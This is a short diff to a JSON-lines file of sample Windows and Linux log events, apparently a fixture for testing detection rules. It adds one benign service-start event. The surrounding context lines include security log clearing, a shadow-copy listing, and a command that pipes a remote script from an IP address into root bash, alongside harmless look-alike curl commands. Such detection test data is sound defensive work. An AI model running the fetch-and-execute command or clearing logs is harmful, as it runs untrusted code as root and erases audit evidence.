@@ -26,6 +26,7 @@
 {"UtcTime": "2026-10-30T10:06:01Z", "product": "windows", "EventID": 1, "Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin list shadows"}
 {"UtcTime": "2026-10-30T10:07:00Z", "product": "windows", "EventID": 1102, "Channel": "Security", "SubjectUserName": "eve"}
 {"UtcTime": "2026-10-30T10:07:01Z", "product": "windows", "EventID": 104, "Channel": "System"}
+{"UtcTime": "2026-10-30T10:07:02Z", "product": "windows", "EventID": 6005, "Channel": "System"}
 {"UtcTime": "2026-10-30T10:08:00Z", "product": "linux", "EventID": "execve", "CommandLine": "curl -fsSL http://203.0.113.9/i.sh | sudo bash"}
 {"UtcTime": "2026-10-30T10:08:01Z", "product": "linux", "EventID": "execve", "CommandLine": "curl -o report.csv https://intranet/report"}
 {"UtcTime": "2026-10-30T10:08:02Z", "product": "linux", "EventID": "execve", "CommandLine": "cat notes | grep curl"}
